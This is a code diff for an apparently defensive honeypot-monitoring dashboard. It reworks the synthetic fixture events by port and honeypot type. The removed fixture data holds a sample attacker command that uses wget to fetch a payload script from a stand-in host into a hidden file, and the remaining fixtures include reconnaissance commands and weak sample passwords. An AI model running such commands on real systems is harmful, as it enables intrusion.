@@ -12,12 +12,12 @@ from elasticsearch import ApiError, Elasticsearch
 from elastic_transport import TransportError
 from PyQt6.QtCore import QAbstractListModel, QByteArray, QModelIndex, QObject, QThread, QTimer, Qt, pyqtProperty, pyqtSignal, pyqtSlot
 
-from modules.events import Acquisition, EventBuffer, TIMEFRAMES, normalize
+from modules.events import Acquisition, EventBuffer, TIMEFRAMES, normalize, target_service
 from modules.system import SystemSampler, control
 
 
 class EventModel(QAbstractListModel):
-    names = ("identity", "timestamp", "honeypot", "country", "countryCode", "sourceIp", "protocol", "latitude", "longitude", "details",
+    names = ("identity", "timestamp", "honeypot", "country", "countryCode", "sourceIp", "protocol", "family", "port", "latitude", "longitude", "details",
              "reputation", "username", "password", "command", "destinationLatitude", "destinationLongitude")
 
     def __init__(self, parent: QObject | None = None) -> None:
@@ -152,6 +152,20 @@ class DataWorker(Worker):
     def run_fixture(self) -> None:
         buffer = EventBuffer()
         tick = 0
+        examples = (
+            (22, "Cowrie", "uname -a; cat /etc/os-release"),
+            (2375, "Honeytrap", "GET /version HTTP/1.1"),
+            (443, "Tanner", "GET /api/login HTTP/1.1"),
+            (5432, "Honeytrap", "Synthetic PostgreSQL startup"),
+            (1080, "Honeytrap", "Synthetic SOCKS handshake"),
+            (65535, "Honeytrap", "Unidentified connection"),
+            (502, "ConPot", "Synthetic Modbus request"),
+            (53, "Ddospot", "Synthetic DNS query"),
+            (445, "Dionaea", "Synthetic SMB session probe"),
+            (25, "Mailoney", "EHLO example.test"),
+            (5060, "Sentrypeer", "Synthetic SIP registration"),
+            (3389, "RDPHoneypot", "Synthetic RDP negotiation"),
+        )
         while not self.stop.is_set():
             tick += 1
             with self.lock:
@@ -161,18 +175,18 @@ class DataWorker(Worker):
                 for rank in range(250 if self.fixture == "burst" else 6):
                     number = rank + tick - 1
                     partial = self.fixture == "partial"
+                    port, honeypot, request = examples[number % len(examples)]
                     hits.append(normalize({
                         "_index": "fixture", "_id": f"{tick}-{number}",
                         "_source": {
                             "@timestamp": (datetime.now(timezone.utc) - timedelta(milliseconds=rank * 10)).isoformat(),
-                            "type": ("Cowrie", "Dionaea", "Tanner", "Cowrie", "Honeytrap", "Tanner")[number % 6],
+                            "type": honeypot,
                             "src_ip": "2001:db8::123" if partial else f"192.0.2.{number % 254 + 1}",
-                            "dest_port": (22, 445, 80, 2222, 445, 443)[number % 6],
+                            "dest_port": port,
                             "username": ("root", "administrator", "", "support", "guest", "")[number % 6],
                             "password": ("admin123", "Password1!", "", "fixture-only", "guest", "")[number % 6],
-                            "input": ("uname -a; cat /etc/os-release\nwget http://198.51.100.9/payload.sh -O /tmp/.cache",
-                                      "Synthetic SMB session probe", "GET /api/login HTTP/1.1")[number % 3],
-                            "ip_rep": ("Known attacker", "Scanner", "Unknown")[number % 3],
+                            "input": request,
+                            "ip_rep": ("Known attacker", "Scanner", "")[number % 3],
                             "geoip_ext": {} if partial else {"latitude": 48.14, "longitude": 11.58},
                             "geoip": {} if partial else {
                                 "country_name": ("Germany", "United States", "Japan", "Brazil", "Netherlands", "Singapore")[number % 6],
@@ -203,8 +217,8 @@ class DataWorker(Worker):
                               for index, (name, code) in enumerate((("Germany", "de"), ("United States", "us"), ("Japan", "jp"), ("Brazil", "br")))] if hits else [],
                 "honeypots": [{"name": name, "count": round((1482, 908, 465, 331)[index] * scale)}
                              for index, name in enumerate(("Cowrie", "Dionaea", "Tanner", "Honeytrap"))] if hits else [],
-                "services": [{"name": name, "count": round((1482, 908, 465, 331)[index] * scale)}
-                             for index, name in enumerate(("SSH / 22", "SMB / 445", "HTTP / 80", "SSH / 2222"))] if hits else [],
+                "services": [{**target_service(port)._asdict(), "count": round(count * scale)}
+                             for port, count in ((22, 1482), (2375, 908), (5432, 465), (1080, 331))] if hits else [],
                 "notice": "Synthetic burst: visible feed and map effects are capped." if self.fixture == "burst" else "",
             }
             if self.fixture == "offline":
